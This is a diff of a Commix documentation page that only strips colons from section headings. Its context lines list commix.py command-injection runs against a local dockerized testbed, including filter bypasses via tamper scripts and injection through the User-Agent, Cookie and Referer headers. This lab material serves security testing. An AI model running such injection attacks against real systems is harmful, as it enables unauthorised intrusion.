@@ -1,6 +1,6 @@
 _**Note:** The following examples are based [dockerized version](https://hub.docker.com/repository/docker/commixproject/commix-testbed) of Commix-testbed (e.g. http://lab:9090)._
 
-### 1. Regular (GET / POST):
+### 1. Regular (GET / POST)
 
 **Classic regular example exploitation:**
 
@@ -148,7 +148,7 @@ _**Note:** The following examples are based [dockerized version](https://hub.doc
 * `python3 commix.py -u "http://lab:9090/scenarios/regular/POST/create_function.php" --data="user=ancst"`
 
 
-### 2. Regex Filters:
+### 2. Regex Filters
 
 **Regex for domain name validation example exploitation:**
 * `python3 commix.py -u "http://lab:9090/scenarios/filters/lax_domain_name.php" --data="addr=127.0.0.1" --suffix="d.e.f"`
@@ -187,7 +187,7 @@ _**Note:** The following examples are based [dockerized version](https://hub.doc
 * `python3 commix.py -u "http://lab:9090/scenarios/filters/multiple_os_commands_blacklisting.php" --data="addr=127.0.0.1" --tamper="uninitializedvariable"`
 
 
-### 3. User-Agent HTTP Header:
+### 3. User-Agent HTTP Header
 
 **Classic user-agent-based example exploitation:**
 * `python3 commix.py -u "http://lab:9090/scenarios/user-agent/ua(classic).php" -p user-agent`
@@ -199,7 +199,7 @@ _**Note:** The following examples are based [dockerized version](https://hub.doc
 * `python3 commix.py -u "http://lab:9090/scenarios/user-agent/ua(eval).php" -p user-agent`
 
 
-### 4. Cookie HTTP Header:
+### 4. Cookie HTTP Header
 
 **Classic cookie-based example exploitation:**
 * `python3 commix.py -u "http://lab:9090/scenarios/cookie/cookie(classic).php" -p addr`
@@ -214,7 +214,7 @@ _**Note:** The following examples are based [dockerized version](https://hub.doc
 * `python3 commix.py -u "http://lab:9090/scenarios/cookie/cookie(eval).php" -p user`
 
 
-### 5. Referer HTTP Header:
+### 5. Referer HTTP Header
 
 **Classic referer-based example exploitation:**
 * `python3 commix.py -u "http://lab:9090/scenarios/referer/referer(classic).php" -p referer`
